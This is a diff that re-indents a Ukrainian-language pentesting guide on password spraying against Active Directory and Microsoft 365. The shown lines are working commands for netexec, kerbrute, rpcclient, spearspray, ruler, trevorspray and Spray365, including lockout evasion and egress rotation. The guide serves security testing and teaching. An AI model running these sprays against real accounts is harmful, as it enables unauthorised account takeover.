@@ -47,7 +47,7 @@ netexec smb <DC_IP> --generate-hosts-file hosts && cat hosts /etc/hosts | sudo s
 
 # Spray a single candidate password against harvested users over SMB
 netexec smb <DC_FQDN> -u users.txt -p 'Password123!' \
---continue-on-success --no-bruteforce --shares
+  --continue-on-success --no-bruteforce --shares
 
 # Validate a hit over WinRM (or use SMB exec methods)
 netexec winrm <DC_FQDN> -u <username> -p 'Password123!' -x "whoami"
@@ -79,7 +79,7 @@ python kerbrute.py -domain jurassic.park -users users.txt -password Password123 
 ```bash
 # https://www.blackhillsinfosec.com/password-spraying-other-fun-with-rpcclient/
 for u in $(cat users.txt); do
-rpcclient -U "$u%Welcome1" -c "getusername;quit" 10.10.10.10 | grep Authority;
+    rpcclient -U "$u%Welcome1" -c "getusername;quit" 10.10.10.10 | grep Authority;
 done
 ```
 #### Із Windows
@@ -163,7 +163,7 @@ spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local
 ```bash
 # Custom LDAP filter (e.g., target specific OU/attributes)
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local \
--q "(&(objectCategory=person)(objectClass=user)(department=IT))"
+  -q "(&(objectCategory=person)(objectClass=user)(department=IT))"
 
 # Use separators/suffixes and an org token consumed by patterns via {separator}/{suffix}/{extra}
 spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local -sep @-_ -suf !? -x ACME
@@ -215,11 +215,11 @@ spearspray -u pentester -p Password123 -d fabrikam.local -dc dc01.fabrikam.local
 Щоб скористатися будь-яким із цих інструментів, вам потрібен список користувачів і пароль або невеликий список паролів для spray.
 ```bash
 ./ruler-linux64 --domain reel2.htb -k brute --users users.txt --passwords passwords.txt --delay 0 --verbose
-[x] Failed: larsson:Summer2020
-[x] Failed: cube0x0:Summer2020
-[x] Failed: a.admin:Summer2020
-[x] Failed: c.cube:Summer2020
-[+] Success: s.svensson:Summer2020
+    [x] Failed: larsson:Summer2020
+    [x] Failed: cube0x0:Summer2020
+    [x] Failed: a.admin:Summer2020
+    [x] Failed: c.cube:Summer2020
+    [+] Success: s.svensson:Summer2020
 ```
 ## Microsoft 365 / Entra ID
 
@@ -238,20 +238,20 @@ trevorspray --recon corp.com
 
 # Spray against the discovered token endpoint with delay/jitter
 trevorspray -u users.txt -p 'Winter2025!' \
---url https://login.windows.net/<tenant-id>/oauth2/token \
---delay 5 --jitter 3 --lockout-delay 60
+  --url https://login.windows.net/<tenant-id>/oauth2/token \
+  --delay 5 --jitter 3 --lockout-delay 60
 
 # Round-robin between multiple SSH egress points
 trevorspray -u users.txt -p 'Winter2025!' \
---url https://login.windows.net/<tenant-id>/oauth2/token \
---ssh root@1.2.3.4 root@4.3.2.1 --delay 5
+  --url https://login.windows.net/<tenant-id>/oauth2/token \
+  --ssh root@1.2.3.4 root@4.3.2.1 --delay 5
 ```
 - За допомогою [**Spray365**](https://github.com/MarkoH17/Spray365) можна заздалегідь створити **план виконання**, який можна відновити, рандомізувати порядок auth і встановити **мінімальну затримку для кожного користувача**, щоб залишатися поза вікном блокування:
 ```bash
 # Generate a plan with shuffled auth order and a per-user minimum delay
 python3 spray365.py generate normal -ep plan.s365 -d corp.com \
--u users.txt -pf passwords.txt --delay 30 -mD 1800 \
--S -rUA
+  -u users.txt -pf passwords.txt --delay 30 -mD 1800 \
+  -S -rUA
 
 # Execute the plan and abort after observing several lockouts
 python3 spray365.py spray -ep plan.s365 -l 5
